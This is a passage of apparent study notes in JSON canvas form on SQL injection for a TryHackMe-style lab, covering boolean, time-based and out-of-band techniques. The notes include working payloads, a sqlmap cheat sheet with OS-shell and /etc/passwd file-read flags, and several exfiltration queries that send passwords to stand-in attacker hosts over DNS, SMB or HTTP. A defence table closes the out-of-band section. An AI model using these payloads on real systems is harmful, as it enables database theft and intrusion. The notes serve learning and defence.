+      "text": "https://website.thm/checkuser?username= admin123' UNION SELECT 1,2,3 from users where username='admin' and password like '38%",
+      "x": 4733,
+      "y": -2380,
+      "width": 559,
+      "height": 65
+    },
+    {
+      "id": "cf0b507bca3e1ae3",
+      "type": "text",
+      "text": "https://website.thm/checkuser?username= admin123' UNION SELECT 1,2,3 from users where username='admin' and password like '3845%",
+      "x": 4733,
+      "y": -2187,
+      "width": 559,
+      "height": 60
+    },
+    {
+      "id": "b3da4983a2212c5c",
+      "type": "file",
+      "file": "images/Pasted image 20261107105746.png",
+      "x": 1742,
+      "y": -2531,
+      "width": 360,
+      "height": 202
+    },
+    {
+      "id": "e53fff48fa68ef41",
+      "type": "file",
+      "file": "images/Pasted image 20261107111109.png",
+      "x": 3442,
+      "y": -2555,
+      "width": 420,
+      "height": 67
+    },
+    {
+      "id": "78e2f1748eed33b1",
+      "type": "file",
+      "file": "images/Pasted image 20261107112742.png",
+      "x": 4733,
+      "y": -2573,
+      "width": 557,
+      "height": 85
+    },
+    {
+      "id": "861ca38c174a5be4",
+      "type": "file",
+      "file": "images/Pasted image 20261107105342.png",
+      "x": 990,
+      "y": -2664,
+      "width": 519,
+      "height": 289
+    },
+    {
+      "id": "bb1a97b4ba067c9d",
+      "type": "file",
+      "file": "images/Pasted image 20261108105100.png",
+      "x": 4102,
+      "y": -20,
+      "width": 911,
+      "height": 547
+    },
+    {
+      "id": "9b404665ea394a78",
+      "type": "text",
+      "text": "```bash\nUPDATE books SET book_name = '$new_book_name', author = '$new_author' WHERE ssn = '123123';\n```",
+      "x": 3903,
+      "y": -541,
+      "width": 878,
+      "height": 83
+    },
+    {
+      "id": "d177a1d9d279109a",
+      "type": "text",
+      "text": "```bash\nUPDATE books SET book_name = 'Testing', author = 'Hacker' WHERE ssn = '12345'; Update books set book_name =\"hacked\"; --'; INSERT INTO logs (page) VALUES ('update.php');\n```",
+      "x": 4153,
+      "y": -228,
+      "width": 1400,
+      "height": 80
+    },
+    {
+      "id": "3aafbc3a0fe580d0",
+      "type": "text",
+      "text": "```bash\n12345'; UPDATE books SET book_name = 'Hacked'; --\n```",
+      "x": 5013,
+      "y": -535,
+      "width": 540,
+      "height": 71
+    },
+    {
+      "id": "58280c0efe58d687",
+      "type": "file",
+      "file": "images/Pasted image 20261107105327.png",
+      "x": 990,
+      "y": -2944,
+      "width": 519,
+      "height": 280
+    },
+    {
+      "id": "cf8007d73fd44d69",
+      "type": "text",
+      "text": "## sqlmap Cheat Sheet\n\n### Basic Scan\n\n|Command|Purpose|\n|---|---|\n|`sqlmap -u \"http://site.com/page?id=1\"`|Basic scan on a URL parameter|\n|`sqlmap -u \"http://site.com/page?id=1\" --batch`|Auto-answer all prompts with defaults (no manual input needed)|\n\n---\n\n### Specifying Data / Request Type\n\n| Flag        | Example                                                                      | Purpose                                                            |\n| ----------- | ---------------------------------------------------------------------------- | ------------------------------------------------------------------ |\n| `--data`    | `sqlmap -u \"http://site.com/login\" --data=\"username=admin&password=test\"`    | Test a POST request body                                           |\n| `--cookie`  | `sqlmap -u \"http://site.com/page\" --cookie=\"id=1; PHPSESSID=abc123\"`         | Inject via a cookie value                                          |\n| `-r`        | `sqlmap -r request.txt`                                                      | Load a full raw HTTP request from a file (e.g. captured from Burp) |\n| `--headers` | `sqlmap -u \"http://site.com/page?id=1\" --headers=\"X-Forwarded-For: 1.1.1.1\"` | Add custom headers, test header-based injection                    |\n\n---\n\n### Choosing What to Target\n\n|Flag|Example|Purpose|\n|---|---|---|\n|`-p`|`sqlmap -u \"http://site.com/page?id=1&cat=2\" -p id`|Only test the specified parameter|\n|`--level`|`sqlmap -u \"...\" --level=3`|Test depth (1–5); higher = more payloads, cookies/headers tested too|\n|`--risk`|`sqlmap -u \"...\" --risk=2`|Payload aggressiveness (1–3); higher = riskier payloads (e.g. time-based)|\n|`--dbms`|`sqlmap -u \"...\" --dbms=MySQL --dbs`|Tell sqlmap the DBMS type in advance (skips fingerprinting, faster/more accurate — e.g. enumerate only MySQL databases)|\n\n---\n\n### Database Enumeration\n\n|Flag|Example|Purpose|\n|---|---|---|\n|`--dbs`|`sqlmap -u \"http://site.com/page?id=1\" --dbs`|List all databases|\n|`--current-db`|`sqlmap -u \"...\" --current-db`|Show current database name|\n|`-D <db> --tables`|`sqlmap -u \"...\" -D sqli_one --tables`|List tables in a specific database|\n|`-D <db> -T <table> --columns`|`sqlmap -u \"...\" -D sqli_one -T users --columns`|List columns in a specific table|\n|`-D <db> -T <table> --dump`|`sqlmap -u \"...\" -D sqli_one -T users --dump`|Dump all data from a table|\n|`-D <db> -T <table> -C <cols> --dump`|`sqlmap -u \"...\" -D sqli_one -T users -C username,password --dump`|Dump only specific columns|\n|`--dump-all`|`sqlmap -u \"...\" --dump-all`|Dump every database/table (heavy, slow)|\n\n---\n\n### User / Privilege Info\n\n|Flag|Example|Purpose|\n|---|---|---|\n|`--current-user`|`sqlmap -u \"...\" --current-user`|Show current DB user|\n|`--users`|`sqlmap -u \"...\" --users`|List all DB users|\n|`--passwords`|`sqlmap -u \"...\" --passwords`|Dump password hashes of DB users|\n|`--privileges`|`sqlmap -u \"...\" --privileges`|Show current user’s privileges|\n|`--is-dba`|`sqlmap -u \"...\" --is-dba`|Check if current user has admin rights|\n\n---\n\n### Shell / OS-Level Access (if privileges allow)\n\n|Flag|Example|Purpose|\n|---|---|---|\n|`--sql-shell`|`sqlmap -u \"...\" --sql-shell`|Get an **interactive SQL shell** — type raw SQL queries directly against the backend DB|\n|`--os-shell`|`sqlmap -u \"...\" --os-shell`|Try to get an interactive **OS shell** (command execution)|\n|`--os-cmd`|`sqlmap -u \"...\" --os-cmd=\"whoami\"`|Run a single OS command|\n|`--file-read`|`sqlmap -u \"...\" --file-read=\"/etc/passwd\"`|Read a file from the server|\n\n---\n\n### Auth / Session Handling\n\n|Flag|Example|Purpose|\n|---|---|---|\n|`--auth-type` + `--auth-cred`|`sqlmap -u \"...\" --auth-type=Basic --auth-cred=\"user:pass\"`|Use HTTP basic auth|\n|`--proxy`|`sqlmap -u \"...\" --proxy=\"http://127.0.0.1:8080\"`|Route traffic through Burp/another proxy|\n\n---\n\n### Output / Convenience\n\n|Flag|Example|Purpose|\n|---|---|---|\n|`--flush-session`|`sqlmap -u \"...\" --flush-session`|Clear cached session data, start fresh|\n|`--tamper`|`sqlmap -u \"...\" --tamper=space2comment`|Apply a tamper script to bypass WAF filtering|\n|`-o`|`sqlmap -u \"...\" -o`|Enable all optimization switches for speed|\n\n---\n\n### Typical Workflow (in order)\n\n```bash\nsqlmap -hh\n\nsqlmap -u \"http://site.com/page?id=1\" --batch                          # 1. Confirm injection\nsqlmap -u \"http://site.com/page?id=1\" --dbs                             # 2. List databases\nsqlmap -u \"http://site.com/page?id=1\" -D sqli_one --tables              # 3. List tables\nsqlmap -u \"http://site.com/page?id=1\" -D sqli_one -T users --columns    # 4. List columns\nsqlmap -u \"http://site.com/page?id=1\" -D sqli_one -T users --dump       # 5. Dump data\n```",
+      "x": 5482,
+      "y": -2635,
+      "width": 700,
+      "height": 1022
+    },
+    {
+      "id": "f1b2b28457cbec09",
+      "type": "text",
+      "text": "https://website.thm/analytics?referrer=admin123' UNION SELECT SLEEP(5),2 where database() like 's%';--",
+      "x": 4829,
+      "y": -2880,
+      "width": 455,
+      "height": 60,
+      "color": "4"
+    },
+    {
+      "id": "3b5bb871b8193429",
+      "type": "text",
+      "text": "https://website.thm/analytics?referrer=admin123' UNION SELECT SLEEP(5),2 where database() like 'p%';--",
+      "x": 5604,
+      "y": -2879,
+      "width": 532,
+      "height": 59,
+      "color": "1"
+    },
+    {
+      "id": "474259e40f743fb6",
+      "type": "file",
+      "file": "images/Pasted image 20261107104219.png",
+      "x": 2862,
+      "y": -3149,
+      "width": 631,
+      "height": 302
+    },
+    {
+      "id": "2c73653d390e6fcd",
+      "type": "text",
+      "text": "## Boolean-Based SQL Injection\n\nThe attacker injects a condition into the query that evaluates to either **true** or **false**, and watches whether the page’s behavior changes depending on which one it is. No data or error message is ever shown directly — the attacker only reads the page’s reaction.\n\n### Basic example\n\nSuppose a page loads a product like this:\n\n```\nhttps://shop.com/product?id=5\n```\n\nThe backend builds:\n\n```sql\nSELECT * FROM products WHERE id = 5\n```\n\nThe attacker first confirms the input is injectable by sending a condition that’s always true, then one that’s always false:\n\n```\nhttps://shop.com/product?id=5 AND 1=1--\n```\n\n```sql\nSELECT * FROM products WHERE id = 5 AND 1=1\n```\n\nSince `1=1` is always true, this behaves exactly like the original query — the product page loads normally.\n\n```\nhttps://shop.com/product?id=5 AND 1=2--\n```\n\n```sql\nSELECT * FROM products WHERE id = 5 AND 1=2\n```\n\nSince `1=2` is always false, no rows match — the page shows “no results,” an empty page, or something visibly different from before.\n\nFrom this difference in behavior alone, the attacker learns:\n\n- The input is not sanitized (it’s injectable)\n- The app reacts differently to true vs. false conditions, which is enough to extract data\n\n### How real data is extracted\n\nOnce the true/false behavior is confirmed, the attacker replaces the condition with a real question about the data, one bit at a time.\n\n```\nhttps://shop.com/product?id=5 AND (SELECT SUBSTRING(username,1,1) FROM users LIMIT 1) = 'a'--\n```\n\nThis asks: “Is the first character of the first username equal to ‘a’?”\n\n- Page loads normally → yes, it’s ‘a’\n- Page looks different → no, try ‘b’, then ‘c’, and so on\n\nOnce the first character is found, the attacker moves to the second character, then the third, repeating this for every character of every row. It’s slow, but it works even when the application never displays any actual data or errors.\n\n### Types of boolean-based SQLi\n\n**1. Content-based (page changes)**  \nThe true and false conditions cause visibly different page content — for example, a product listing appears vs. an empty results section. This is the most common form and the easiest to spot during testing.\n\n**2. Status-code-based**  \nSometimes the visible page content looks identical, but the HTTP status code differs — for example, a true condition returns `200 OK` while a false condition returns `404 Not Found` or `500 Internal Server Error`. The attacker checks the response code instead of the rendered page.\n\n**3. Length-based**  \nThe page content may look similar at a glance, but the response length (number of characters/bytes) differs slightly between true and false conditions. Automated tools often compare response length rather than visually comparing pages, since it’s easier to measure precisely.\n\n### When the difference isn’t obvious on the page\n\nSometimes there’s no dramatic visual change, just a subtle difference that’s easy to miss by eye. Attackers (and testers) check for it in:\n\n- **Response length:** comparing byte count between requests using a proxy like Burp Suite.\n- **HTTP status codes:** visible in the Network tab of browser DevTools, even if the rendered page looks the same.\n- **Minor DOM differences:** an extra empty `<div>`, a missing element, or a changed class, visible only in “View Page Source,” not in the rendered page.\n- **API/JSON responses:** a field like `\"found\": true` vs `\"found\": false` in the raw response, even if the front-end displays the same generic message either way.\n\nThis is why testers compare full raw responses side by side instead of relying on what’s visually rendered, since boolean differences can be very subtle.\n\n### Why it’s effective despite showing no data directly\n\nEven without reading any actual output, boolean-based SQLi can eventually extract:\n\n- Full table contents, character by character\n- Table and column names via `information_schema`\n- Confirmation of whether specific data exists (e.g., “does a user named admin exist?”)",
+      "x": 2122,
+      "y": -3560,
+      "width": 590,
+      "height": 700
+    },
+    {
+      "id": "6fd420af7b4a90a6",
+      "type": "text",
+      "text": "## Time-Based Blind SQL Injection\n\nThe attacker injects a condition that makes the database **pause for a few seconds only if the condition is true**, and measures the response time instead of reading any data or error message. This is used when the page shows **no visible difference at all** between true and false — not even the subtle differences boolean-based SQLi relies on.\n\n### Basic example\n\nSuppose a page loads a product like this:\n\n```\nhttps://shop.com/product?id=5\n```\n\nThe backend builds:\n\n```sql\nSELECT * FROM products WHERE id = 5\n```\n\nThe attacker first confirms the injection works by forcing a deliberate delay (MySQL example):\n\n```\nhttps://shop.com/product?id=5 AND IF(1=1, SLEEP(5), 0)--\n```\n\n```sql\nSELECT * FROM products WHERE id = 5 AND IF(1=1, SLEEP(5), 0)\n```\n\nSince `1=1` is always true, the database sleeps for 5 seconds before responding. The attacker notices the page took noticeably longer to load than usual.\n\n```\nhttps://shop.com/product?id=5 AND IF(1=2, SLEEP(5), 0)--\n```\n\nSince `1=2` is always false, `SLEEP(5)` never runs, and the page responds instantly, just like a normal request.\n\nFrom this timing difference alone, the attacker learns:\n\n- The input is injectable\n- They can control the database’s behavior purely through response delay, with zero visible output\n\n### How real data is extracted\n\nOnce the delay is confirmed, the attacker replaces the condition with a real question about the data, one character at a time:\n\n```\nhttps://shop.com/product?id=5 AND IF((SELECT SUBSTRING(username,1,1) FROM users LIMIT 1)='a', SLEEP(5), 0)--\n```\n\nThis asks: “Is the first character of the first username ‘a’?”\n\n- 5-second delay → yes, it’s ‘a’\n- Instant response → no, try ‘b’, then ‘c’, and so on\n\nThis is repeated for every character of every row, so it’s extremely slow compared to other types, but it still fully works even when the page gives absolutely no visible feedback of any kind.\n\n### Equivalent syntax in other databases\n\nSince `SLEEP()` is MySQL-specific, other databases use their own delay functions:\n\n- **MySQL:** `SLEEP(5)`\n- **PostgreSQL:** `pg_sleep(5)`\n- **SQL Server:** `WAITFOR DELAY '0:0:5'`\n- **Oracle:** `DBMS_LOCK.SLEEP(5)` (or a heavy query used to simulate delay)\n\n### When the delay isn’t obvious\n\nNetwork latency, server load, or slow pages can make small delays hard to notice by eye. Testers handle this by:\n\n- **Measuring precisely:** using a proxy like Burp Suite (with the Intruder or Repeater tool) to record exact response times rather than guessing.\n- **Using a clear baseline:** comparing a normal request’s response time against the injected one, often repeating each test a few times to rule out normal network variance.\n- **Choosing a large enough delay:** a 5–10 second `SLEEP()` is deliberately long enough that it can’t be confused with ordinary server lag.\n- **Checking raw timing in DevTools:** the Network tab shows exact request duration, useful when the rendered page gives no visual clue at all.\n\n### Why it’s effective despite zero visible output\n\nEven when an application shows nothing — no data, no errors, no behavioral difference on the page — time-based SQLi can still eventually extract:\n\n- Full table contents, character by character\n- Table and column names via `information_schema`\n- Confirmation of whether specific data or an account exists",
+      "x": 3642,
+      "y": -3560,
+      "width": 640,
+      "height": 700
+    },
+    {
+      "id": "293bd2012b5cb78c",
+      "type": "file",
+      "file": "images/Pasted image 20261107114836.png",
+      "x": 4677,
+      "y": -3130,
+      "width": 758,
+      "height": 240,
+      "color": "4"
+    },
+    {
+      "id": "bbaab1f64c67aea5",
+      "type": "file",
+      "file": "images/Pasted image 20261107114933.png",
+      "x": 5482,
+      "y": -3130,
+      "width": 775,
+      "height": 240,
+      "color": "1"
+    },
+    {
+      "id": "e86f9826ad63394d",
+      "type": "text",
+      "text": "",
+      "x": 760,
+      "y": 2928,
+      "width": 50,
+      "height": 61
+    },
+    {
+      "id": "cc9e21e58ebf2acd",
+      "type": "text",
+      "text": "",
+      "x": -700,
+      "y": 2929,
+      "width": 220,
+      "height": 60
+    },
+    {
+      "id": "4b92b1790bd39939",
+      "type": "text",
+      "text": "```bash\nimpacket-smbserver -smb2support -comment \"My Logs Server\" -debug logs /tmp\n```",
+      "x": 1340,
+      "y": 2940,
+      "width": 671,
+      "height": 75
+    },
+    {
+      "id": "ecdff705921bdc6b",
+      "type": "file",
+      "file": "images/Pasted image 20261109115459.png",
+      "x": 3168,
+      "y": 2940,
+      "width": 752,
+      "height": 752
+    },
+    {
+      "id": "eb58803fc1fd1212",
+      "type": "file",
+      "file": "images/Pasted image 20261107104157.png",
+      "x": 2862,
+      "y": -3500,
+      "width": 631,
+      "height": 351
+    },
+    {
+      "id": "75d452c01820dc7f",
+      "type": "file",
+      "file": "images/Pasted image 20261107121538.png",
+      "x": 6520,
+      "y": -2291,
+      "width": 640,
+      "height": 786
+    },
+    {
+      "id": "f0b54be93c4eeff7",
+      "type": "file",
+      "file": "images/Pasted image 20261107121509.png",
+      "x": 6520,
+      "y": -2520,
+      "width": 897,
+      "height": 180
+    },
+    {
+      "id": "9190b8925d7e4673",
+      "type": "file",
+      "file": "images/Pasted image 20261109115221.png",
+      "x": 1452,
+      "y": 3200,
+      "width": 1119,
+      "height": 320
+    },
+    {
+      "id": "add6e5fbd5f9bdf4",
+      "type": "file",
+      "file": "images/Pasted image 20261109115540.png",
+      "x": 4500,
+      "y": 3227,
+      "width": 660,
+      "height": 178
+    },
+    {
+      "id": "adb6bc2496a7cd2d",
+      "type": "text",
+      "text": "The core principle underlying OOB SQL injection is a single architectural constraint: **the channel carrying the payload in is governed by the application’s response logic, while the channel carrying data out is not.** This asymmetry is what makes OOB exploitation possible — and it’s also why the two channels are never, by design, the same protocol.\n\n#### 1. The Attack Channel Is a Dead End for Data Retrieval\n\nHTTP request/response is a request-reply protocol owned entirely by the vulnerable application. If the developer suppresses query output, sanitizes error messages, or a WAF logs and blocks anomalous responses, that channel becomes permanently opaque to the attacker. Regardless of whether the injected query executes successfully on the backend, there is no visibility into its result through this channel. The attack channel’s utility is limited strictly to _delivering_ the payload — it cannot be relied upon to return data.\n\n#### 2. The Database Server Possesses Outbound Capabilities the Application Cannot Govern\n\nWhen a query such as `SELECT ... INTO OUTFILE '\\\\attacker\\share\\...'` or a DNS-triggering function executes, the resulting network connection does not originate from the web application — it originates from the **database engine itself**, using its own OS-level network stack (SMB client, DNS resolver, outbound HTTP library). This represents a fundamentally separate code path from “render an HTTP response to the browser.” Because the application’s output filtering and WAF protections operate solely on the HTTP response pipeline, they have no visibility into — and no control over — this parallel channel.\n\n#### 3. The Channels Must Differ Because the Objective Is to Bypass Monitoring on the First One\n\nAttempting to exfiltrate data back over HTTP to the same application simply reintroduces in-band extraction — the exact method already established as ineffective (no reflected output, active WAF inspection of response bodies, etc.). The second channel must therefore satisfy two conditions:\n\n- **It must be something the database server is natively capable of initiating** — SMB file writes, DNS resolution, or outbound HTTP requests via functions like `UTL_HTTP`.\n- **It must fall outside the scope of what the application’s monitoring layer inspects** — a DNS resolver log or an SMB handshake is not traffic a WAF watching HTTP response bodies will ever observe.\n\n#### Summary\n\nThe attack channel is constrained by what the _application_ permits the attacker to see. The data channel is constrained only by what the _database server’s host operating system_ can reach across the network. These represent two structurally distinct trust boundaries — and this distinction is precisely why OOB SQL injection succeeds where in-band and even blind techniques fail. The two channels are never the same protocol by convention; they are necessarily different **by architectural design**.",
+      "x": 6280,
+      "y": 2080,
+      "width": 760,
+      "height": 1140
+    },
+    {
+      "id": "a4305d28f64f6a34",
+      "type": "text",
+      "text": "## Out-of-Band SQL Injection\n\nOut-of-band SQL injection is an attack where the attacker sends malicious SQL through a website’s input, but instead of seeing the results on the same page, the stolen data is sent out through a **completely different channel**, like a DNS request or an HTTP request to a server the attacker controls.\n\nIt works because some databases have built-in functions that can make outbound network connections. If the app passes unsanitized input into a query, the attacker can inject a command that tells the database to package up sensitive data and send it to a domain or server they own, rather than returning it in the page’s response.\n\n“Out-of-band” just means the attack goes in through the application, but the results come back through a separate route entirely, not through the web page. This is typically used when:\n\n1. The response is too slow for time-based blind techniques to be practical.\n2. The page shows no usable output or errors at all, so even blind SQLi is unreliable.\n3. The database supports functions capable of making external network calls (common in SQL Server and Oracle).\n\n**Example (SQL Server):**\n\n```sql\n'; EXEC master..xp_dirtree '\\\\attacker-server.com\\'+(SELECT password FROM users WHERE username='admin')+'\\share'--\n```\n\nThis tricks the database into trying to resolve a network path that includes the stolen password as part of the domain name. That DNS lookup travels to the attacker’s own DNS server, where they can read it straight out of their server logs, even though the web page itself showed nothing.\n\nIt’s dangerous because it can succeed even when every other channel is blocked or silent, letting an attacker exfiltrate data without needing to see anything in the browser at all, as long as the database server has outbound network access.",
+      "x": 1002,
+      "y": -4116,
+      "width": 888,
+      "height": 616
+    },
+    {
+      "id": "5b20a931297265f9",
+      "type": "text",
+      "text": "https://website.thm/analytics?referrer=admin123' UNION SELECT 1,SLEEP(5);--",
+      "x": 4634,
+      "y": -3360,
+      "width": 615,
+      "height": 60
+    },
+    {
+      "id": "9b00a0a0b02e3838",
+      "type": "file",
+      "file": "images/Pasted image 20261107113321.png",
+      "x": 4677,
+      "y": -3560,
+      "width": 528,
+      "height": 160
+    },
+    {
+      "id": "c2bf25f975911ed9",
+      "type": "text",
+      "text": "### Out-of-Band (OOB) SQL Injection\n\n#### When to use OOB\n\nOnly when **everything else fails**:\n\n- In-Band won’t work → no results/errors shown on page\n- Boolean-based won’t work → page looks the same no matter what\n- Time-based won’t work → network too unstable, or `SLEEP()` is blocked\n- Output is sanitized, encoded, or suppressed by stored procedures / app-level constraints, so even a successful query gives you nothing back on the page\n\n**One requirement must be true:** the database server itself can reach an external resource — internet (DNS/HTTP) or at least the local network (SMB). If outbound access is fully blocked, OOB is impossible.\n\n---\n\n#### How it works (2 channels)\n\n|Channel|What it is|\n|---|---|\n|**Attack channel**|Your normal injection request to the web app|\n|**Data channel**|A _separate_ outbound request (DNS, HTTP, or SMB) the database makes to your server, carrying the stolen data|\n\nYou never see the data on the page — it shows up on your own listening server/share instead. This is also why OOB is stealthier: IDS/WAFs that monitor and log _response content_ for suspicious data never see anything, since the exfiltration never travels back through the application’s response channel at all.\n\n---\n\n#### Techniques by database engine\n\n| DB Engine           | Primary Technique                          | Channel                                             | Notes                                                       |\n| ------------------- | ------------------------------------------ | --------------------------------------------------- | ----------------------------------------------------------- |\n| **MySQL / MariaDB** | `SELECT ... INTO OUTFILE` or `LOAD_FILE()` | File write → SMB/HTTP read, or UNC-path DNS trigger | Subject to `secure_file_priv` restrictions (see below)      |\n| **MSSQL**           | `xp_cmdshell` + `bcp`                      | SMB share                                           | Requires `xp_cmdshell` enabled (off by default)             |\n| **MSSQL**           | `xp_dirtree` / `xp_fileexist`              | DNS (UNC path lookup)                               | Often available even when `xp_cmdshell` is locked down      |\n| **MSSQL**           | `OPENROWSET` / `BULK INSERT`               | HTTP/file                                           | Interacts with external data sources directly               |\n| **Oracle**          | `UTL_HTTP` package                         | HTTP request                                        | Sends data as a URL parameter to attacker-controlled server |\n| **Oracle**          | `UTL_FILE` package                         | File write                                          | Similar constraints to MySQL’s OUTFILE                      |\n\n---\n\n#### MySQL: `INTO OUTFILE` → SMB exfiltration\n\n```sql\n1'; SELECT @@version INTO OUTFILE '\\\\\\\\ATTACKBOX_IP\\\\logs\\\\out.txt'; --\n```\n\n**Dissected:**\n\n- `1'` — closes the original string in the vulnerable query\n- `;` — terminates the first statement (requires a sink that supports stacked/multi-queries, e.g. `mysqli::multi_query`)\n- `SELECT @@version INTO OUTFILE '\\\\ATTACKBOX_IP\\logs\\out.txt';` — writes the query result to an SMB share you control\n- `--` — comments out the rest of the original query to avoid a syntax error\n\n**Setup to catch it (attacker side, using Impacket):**\n\n```bash\ncd /opt/impacket/examples\nsmbserver.py -smb2support -comment \"My Logs Server\" -debug logs /tmp\n```\n\nThen connect to verify receipt:\n\n```bash\nsmbclient //ATTACKBOX_IP/logs -U guest -N\nls\n```\n\nThe exfiltrated data lands in `/tmp/out.txt` on the attacking machine — fully out-of-band from the HTTP response the app returned.\n\nWorks on both Windows and Linux MySQL hosts, but UNC-path (`\\\\host\\share`) writes are native to Windows; Linux needs the share mounted or accessed via `smbclient`.\n\n---\n\n#### MySQL: DNS exfiltration variant\n\n```sql\nSELECT LOAD_FILE(CONCAT('\\\\\\\\', (SELECT database()), '.attacker.com\\\\share'));\n```\n\n**What happens:**\n\n1. Gets the database name (e.g. `webapp_db`)\n2. Builds a fake UNC path: `\\\\webapp_db.attacker.com\\share`\n3. MySQL attempts to resolve that path → triggers a DNS lookup\n4. Your DNS server logs `webapp_db.attacker.com` → that’s the stolen data\n\nWorks best on **Windows-based MySQL servers**, since UNC-path resolution is a Windows networking behavior.\n\n> **MySQL/MariaDB has no native HTTP or DNS function.** True HTTP exfiltration (`http_post()`-style calls) or DNS lookups beyond the UNC-path trick require a custom **User Defined Function (UDF)** or external script support — not something available out of the box, and installing a UDF itself typically requires elevated privileges.\n\n---\n\n#### MSSQL: three tricks\n\n**1. `xp_dirtree`** — forces a DNS/SMB lookup, often available even when other extended procedures are locked down:\n\n```sql\nEXEC master..xp_dirtree '\\\\attacker.com\\share';\n```\n\n**2. xp_fileexist** — similar DNS/UNC trigger, used when `xp_dirtree` is filtered:\n\n```sql\nEXEC master..xp_fileexist '\\\\attacker.com\\share\\file.txt';\n```\n\nBoth `xp_dirtree` and `xp_fileexist` are part of the `master` database’s extended stored procedures and are often left enabled by default even in locked-down MSSQL instances, since admins tend to focus on disabling `xp_cmdshell` (the obviously dangerous one) while overlooking these.\n\n**3. xp_cmdshell + bcp** — full command execution, writing query output to an SMB share:\n\nsql\n\n```sql\nEXEC xp_cmdshell 'bcp \"SELECT sensitive_data FROM users\" queryout \"\\\\10.10.58.187\\logs\\out.txt\" -c -T';\n```\n\nDissected:\n\n- `xp_cmdshell` — runs an OS-level shell command from within SQL Server (disabled by default since SQL Server 2005; must be explicitly enabled via `sp_configure`)\n- `bcp` — the Bulk Copy Program utility, used here to run a query and export its results\n- `queryout \"\\\\10.10.58.187\\logs\\out.txt\"` — writes the output to a UNC path, i.e. your SMB share\n- `-c -T` — `-c` specifies character data format, `-T` uses a trusted connection instead of prompting for SQL credentials\n\nBecause `xp_cmdshell` is disabled by default, attackers generally only reach for it if they’ve already escalated privileges or found it pre-enabled — `xp_dirtree`/`xp_fileexist` are the more commonly viable first attempts.\n\n**Encoding data for exfiltration via DNS (MSSQL variant):**\n\nsql\n\n```sql\nDECLARE @data VARCHAR(1024)\nSELECT @data = (SELECT TOP 1 password FROM users)\nEXEC('master..xp_dirtree \"\\\\' + @data + '.attacker.com\\share\"')\n```\n\nThis concatenates stolen data directly into the hostname of the lookup, so it shows up in your DNS server’s query logs — useful when data is short (usernames, hashes, single column values) since DNS labels have a 63-character limit per subdomain segment.\n\n### Oracle: UTL_HTTP exfiltration\n\n```sql\nSELECT UTL_HTTP.REQUEST('http://attacker.com/exfil?data=' || (SELECT password FROM users WHERE ROWNUM=1)) FROM dual;\n```\n\n- `UTL_HTTP.REQUEST()` performs an HTTP GET and returns the response body\n- Concatenating the stolen value into the query string means it arrives at the attacker’s web server logs as soon as Oracle evaluates the expression — no multi-query or stacked query needed, since it’s a single SELECT\n- Requires the `UTL_HTTP` package to have execute privileges granted to the current user, which is common in default Oracle installs but increasingly restricted in hardened ones\n\nOracle also supports exfiltration via **error-based OOB**, forcing a DNS lookup through malformed XML/XXE-style functions such as `UTL_INADDR.GET_HOST_ADDRESS()`:\n\nsql\n\n```sql\nSELECT UTL_INADDR.GET_HOST_ADDRESS((SELECT password FROM users WHERE ROWNUM=1) || '.attacker.com') FROM dual;\n```\n\nThis resolves the stolen value as a DNS hostname lookup, logged on your authoritative DNS server — functionally identical in spirit to the MSSQL `xp_dirtree` trick above.\n\n### The `secure_file_priv` obstacle (MySQL/MariaDB)\n\n|Setting|Effect|\n|---|---|\n|`secure_file_priv = NULL`|File import/export entirely disabled|\n|`secure_file_priv = '/some/path/'`|Reads/writes restricted to that directory only|\n|`secure_file_priv = ''` (empty string)|No restriction — attacker can write anywhere the MySQL process has OS permissions|\n\nSince attackers typically can’t directly query this variable through a blind/OOB-only injection point, the practical approach is trial and error: attempt `INTO OUTFILE` against a few likely-writable paths (`/tmp/`, `/var/www/html/`, etc.) and see whether the SMB/DNS callback fires. A failed write produces a SQL error on the _attack channel_ even though the goal is OOB — so error-based feedback can still help calibrate the payload even when the actual data exfiltration is out-of-band.\n\n### Detection and defense against OOB SQLi\n\n|Defense|Why it works|\n|---|---|\n|Egress filtering on the DB server|If the database host can’t resolve external DNS or open outbound HTTP/SMB connections, the OOB channel has nowhere to go — the single most effective control|\n|Disable dangerous features|`xp_cmdshell` off (default), restrict/revoke `UTL_HTTP`/`UTL_TCP` execute grants in Oracle, set `secure_file_priv` to a locked-down path or NULL in MySQL|\n|Parameterized queries|Same root fix as every other injection class — if input can’t break out of the data context, none of the stacked-query or concatenation tricks above execute at all|\n|Least privilege DB accounts|App’s DB user shouldn’t have `FILE` privilege (MySQL), `xp_cmdshell` execute rights (MSSQL), or `UTL_HTTP`/`UTL_FILE` grants (Oracle) unless absolutely required|\n|DNS/SMB egress monitoring|Logging and alerting on unexpected outbound DNS queries or SMB connections from database servers can catch exfiltration attempts even if the injection itself succeeds|\n|Disable multi-statement/stacked queries at the driver level|Many of the MySQL payloads above require `multi_query()` or equivalent; forcing single-statement execution (common in parameterized APIs) closes this off|\n\nThe throughline across every technique in this table, same as with encoding-based bypasses earlier: **OOB SQLi is still SQL injection** — it only becomes viable because the underlying query is unparameterized and the database happens to have outbound network capability. Fix the injection at the query-construction layer and the entire OOB channel, DNS, SMB, or HTTP, becomes irrelevant regardless of what the database server can reach.",
+      "x": 1005,
+      "y": -3396,
+      "width": 883,
+      "height": 316
+    },
+    {
+      "id": "c7b9b3e7a80998ed",
+      "type": "text",
+      "text": "## Blind-SQLi\n\nBlind SQL injection is an attack where the attacker sends malicious SQL through a website’s input, but unlike in-band SQLi, the page doesn’t show any query results or error messages. There’s nothing to read directly.\n\nIt still works because the app is unsafely building queries with user input, the same root flaw as in-band SQLi. The difference is just that the attacker can’t see the output, so instead of reading stolen data off the page, they ask the database true/false questions and watch how the application behaves to figure out the answer, one piece of information at a time.\n\n“Blind” means the attacker gets no direct feedback, only indirect clues from the app’s behavior. There are two common kinds:\n\n1. **Boolean-based:** the attacker injects a condition that is either true or false, and the page reacts differently depending on which one it is, such as showing a normal page versus an empty one.\n2. **Time-based:** the attacker makes the database pause for a few seconds when a condition is true, and measures the delay in the response, since the page itself looks identical either way.\n\nIt’s dangerous because, even with zero visible output, an attacker can still eventually extract entire tables, usernames, passwords, or confirm whether specific data exists, just much more slowly than in-band attacks, which is why it’s usually automated.",
+      "x": 2929,
+      "y": -4280,
+      "width": 953,
+      "height": 444
+    },
+    {
+      "id": "88c33a395d2e8a02",
+      "type": "text",
+      "text": "Inferential (Blind) SQL Injection\n",
+      "x": 2980,
+      "y": -4440,
+      "width": 277,
+      "height": 50
+    },
+    {
+      "id": "bf5a0c0752734c6a",
+      "type": "file",
+      "file": "images/Pasted image 20261107105106.png",
+      "x": 2080,
+      "y": -4138,
+      "width": 527,
+      "height": 280
+    },
+    {
